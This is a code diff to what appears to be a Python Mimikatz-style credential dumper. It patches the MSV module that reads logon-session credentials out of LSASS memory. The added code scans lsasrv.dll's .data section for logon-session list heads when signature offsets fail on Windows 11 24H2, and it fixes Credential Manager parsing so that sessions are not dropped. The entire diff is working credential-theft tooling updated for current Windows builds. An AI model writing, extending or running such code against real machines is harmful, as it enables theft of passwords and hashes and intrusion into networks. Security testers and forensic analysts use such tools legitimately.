@@ -303,46 +303,169 @@ class MsvDecryptor(PackageDecryptor):
 		
 		self.current_logonsession = None
 
+	def _rd(self, addr, size):
+		"""Read `size` bytes at absolute address `addr` via the underlying reader."""
+		self.reader.move(addr)
+		return self.reader.read(size)
+
+	def _ptr_plausible(self, ptr):
+		return ptr is not None and 0x10000 < ptr < 0x7fffffffffff
+
+	def _is_msv_entry(self, addr, entry_size = 0x140):
+		"""Heuristic validation that `addr` points to a KIWI_MSV1_0_LIST_6x logon session entry."""
+		try:
+			d = self._rd(addr, entry_size)
+		except Exception:
+			return False
+		q = lambda o: int.from_bytes(d[o:o+8], 'little', signed = False)
+		w = lambda o: int.from_bytes(d[o:o+2], 'little', signed = False)
+		# LUID @ 0x70 must be nonzero
+		if q(0x70) == 0:
+			return False
+		# UserName UNICODE_STRING @ 0xa0: Length + plausible buffer
+		for uoff in (0xa0, 0xb0):
+			ulen = w(uoff)
+			if ulen == 0:
+				continue
+			if ulen > 0x400:
+				return False
+			buf = q(uoff + 8)
+			if not self._ptr_plausible(buf):
+				return False
+			try:
+				s = self._rd(buf, ulen).decode('utf-16-le')
+			except Exception:
+				return False
+			if not all(0x20 <= ord(c) < 0x3000 or c in ' $.' for c in s):
+				return False
+		return True
+
+	def _find_logonlist_head_scan(self):
+		"""
+		Fallback for builds where the stock signature offsets resolve a wrong address.
+		Scans lsasrv .data for bidirectionally-consistent LIST_ENTRY heads and returns
+		the head whose entries look like MSV logon sessions.
+		"""
+		base = None
+		for mod in self.reader.modules:
+			if str(mod.name).lower().endswith('lsasrv.dll'):
+				base = mod.baseaddress
+				size = mod.size
+				break
+		if base is None:
+			raise Exception('lsasrv.dll module not found for head scan')
+		# parse PE header for .data section
+		e_lfanew = int.from_bytes(self._rd(base + 0x3c, 4), 'little')
+		nsec = int.from_bytes(self._rd(base + e_lfanew + 6, 2), 'little')
+		sec0 = base + e_lfanew + 24 + int.from_bytes(self._rd(base + e_lfanew + 20, 2), 'little')
+		data_rva = data_size = None
+		for i in range(nsec):
+			so = sec0 + i * 40
+			name = self._rd(so, 8).rstrip(b'\x00')
+			vsz = int.from_bytes(self._rd(so + 8, 4), 'little')
+			va = int.from_bytes(self._rd(so + 12, 4), 'little')
+			ch = int.from_bytes(self._rd(so + 36, 4), 'little')
+			if name == b'.data':
+				data_rva, data_size = va, max(vsz, 0x1000)
+				break
+		if data_rva is None:
+			raise Exception('.data section not found in lsasrv')
+		d0, d1 = base + data_rva, base + data_rva + data_size
+		raw = self._rd(d0, d1 - d0)
+		best_head, best_count = None, 0
+		for off in range(0, len(raw) - 16, 8):
+			A = d0 + off
+			F, B = int.from_bytes(raw[off:off+8], 'little'), int.from_bytes(raw[off+8:off+16], 'little')
+			if not self._ptr_plausible(F) or not self._ptr_plausible(B):
+				continue
+			try:
+				blinkback = int.from_bytes(self._rd(F + 8, 8), 'little')
+			except Exception:
+				continue
+			if blinkback != A:
+				continue
+			# walk the list, count valid-looking MSV entries
+			seen, count, cur = set(), 0, F
+			for _ in range(256):
+				if cur == A or cur in seen or not self._ptr_plausible(cur):
+					break
+				seen.add(cur)
+				if self._is_msv_entry(cur):
+					count += 1
+				try:
+					cur = int.from_bytes(self._rd(cur, 8), 'little')
+				except Exception:
+					break
+			if count > best_count:
+				best_head, best_count = A, count
+		if best_head is None or best_count == 0:
+			raise Exception('No MSV-like LIST_ENTRY head found in lsasrv .data')
+		self.log('Head scan found LogonSessionList @ %s with %d entries' % (hex(best_head), best_count))
+		return best_head
+
 	def find_first_entry(self):
 		#finding signature
-		#input('sig %s' % self.decryptor_template.signature.hex())
-		#input('sig %s' % self.decryptor_template.first_entry_offset)
 		position = self.find_signature('lsasrv.dll',self.decryptor_template.signature)
 		self.log('Signature position @ %s' % hex(position))
 
-		#getting logon session count
 		self.logon_session_count = 1
-		if self.sysinfo.architecture == KatzSystemArchitecture.X64:
-			if self.sysinfo.buildnumber >= WindowsBuild.WIN_8.value or (WindowsMinBuild.WIN_8.value <= self.sysinfo.buildnumber < WindowsMinBuild.WIN_BLUE.value and self.sysinfo.msv_dll_timestamp > 0x60000000):
-				self.log('Logon session count PTR @ %s' % hex(position + self.decryptor_template.offset2))
-				ptr_entry_loc = self.reader.get_ptr_with_offset(position + self.decryptor_template.offset2)
-				self.log('Logon session count PTR -> %s' % hex(ptr_entry_loc))
-				self.reader.move(ptr_entry_loc)
-				self.logon_session_count = int.from_bytes(self.reader.read(1), byteorder = 'big', signed = False)
-				self.log('Logon session count: %s' % self.logon_session_count)
+		#getting logon session ptr (stock logic, wrapped for validation)
+		ptr_entry = None
+		ptr_entry_loc = None
+		try:
+			#getting logon session count (stock behavior, only trusted if the head validates)
+			if self.sysinfo.architecture == KatzSystemArchitecture.X64:
+				if self.sysinfo.buildnumber >= WindowsBuild.WIN_8.value or (WindowsMinBuild.WIN_8.value <= self.sysinfo.buildnumber < WindowsMinBuild.WIN_BLUE.value and self.sysinfo.msv_dll_timestamp > 0x60000000):
+					self.log('Logon session count PTR @ %s' % hex(position + self.decryptor_template.offset2))
+					count_ptr_loc = self.reader.get_ptr_with_offset(position + self.decryptor_template.offset2)
+					self.log('Logon session count PTR -> %s' % hex(count_ptr_loc))
+					self.reader.move(count_ptr_loc)
+					self.logon_session_count = int.from_bytes(self.reader.read(1), byteorder = 'big', signed = False)
+					self.log('Logon session count: %s' % self.logon_session_count)
 
-		#getting logon session ptr
-		self.log('Logon session PTR @ %s' % hex(position + self.decryptor_template.first_entry_offset))
-		additional_offset = 0
-		if self.decryptor_template.first_entry_offset_correction != 0:
-			self.log('This template uses offset correction!')
-			offsetpos = position + self.decryptor_template.first_entry_offset_correction
-			self.log('Fetching additional offset from %s' % hex(offsetpos))
-			self.reader.move(offsetpos)
-			additional_offset = int.from_bytes(self.reader.read(4), byteorder = 'little', signed = False)
-			self.log('Additional offset value: %s' % hex(additional_offset))
-			
-		ptr_entry_loc = self.reader.get_ptr_with_offset(position + self.decryptor_template.first_entry_offset) + additional_offset		
-		self.log('Logon session PTR -> %s' % hex(ptr_entry_loc))
-		ptr_entry = self.reader.get_ptr(ptr_entry_loc) 
-		self.log('Logon session @ %s' % hex(ptr_entry))
+			self.log('Logon session PTR @ %s' % hex(position + self.decryptor_template.first_entry_offset))
+			additional_offset = 0
+			if self.decryptor_template.first_entry_offset_correction != 0:
+				self.log('This template uses offset correction!')
+				offsetpos = position + self.decryptor_template.first_entry_offset_correction
+				self.log('Fetching additional offset from %s' % hex(offsetpos))
+				additional_offset = int.from_bytes(self._rd(offsetpos, 4), byteorder = 'little', signed = False)
+				self.log('Additional offset value: %s' % hex(additional_offset))
+				
+			ptr_entry_loc = self.reader.get_ptr_with_offset(position + self.decryptor_template.first_entry_offset) + additional_offset		
+			self.log('Logon session PTR -> %s' % hex(ptr_entry_loc))
+			ptr_entry = self.reader.get_ptr(ptr_entry_loc) 
+			self.log('Logon session @ %s' % hex(ptr_entry))
+		except Exception as e:
+			self.log('Stock resolution failed: %s' % e)
+
+		# validate the resolved list head: entry's Blink must point back at the head
+		# (on Win11 24H2+ the stock correction resolves a wrong address)
+		valid = False
+		if ptr_entry is not None and self._ptr_plausible(ptr_entry_loc):
+			try:
+				back = int.from_bytes(self._rd(ptr_entry + 8, 8), 'little')
+				valid = (back == ptr_entry_loc)
+			except Exception:
+				valid = False
+			if valid and not self._is_msv_entry(ptr_entry):
+				valid = False
+		if not valid:
+			self.log('Stock head invalid for this build -- falling back to .data head scan')
+			ptr_entry_loc = self._find_logonlist_head_scan()
+			self.logon_session_count = 1  # scanned head is a single circular list; walk covers all entries
+			ptr_entry = int.from_bytes(self._rd(ptr_entry_loc, 8), 'little')
+			self.log('Scanned head -> %s' % hex(ptr_entry))
 		return ptr_entry, ptr_entry_loc
 
 	
 	def add_entry(self, entry):
 		self.current_logonsession = LogonSession.parse(entry, self.reader)
 
-		if entry.CredentialManager.value != 0:
+		# On Win11 24H2+ this field holds flags (eg. 0x20007d0), not a pointer.
+		# Treating any nonzero value as a pointer makes parse_credman_credentials
+		# throw on garbage, the exception is swallowed upstream and the session is dropped.
+		if entry.CredentialManager.value > 0x10000000000:
 			self.parse_credman_credentials(entry)
 		
 		if entry.Credentials_list_ptr.value != 0:
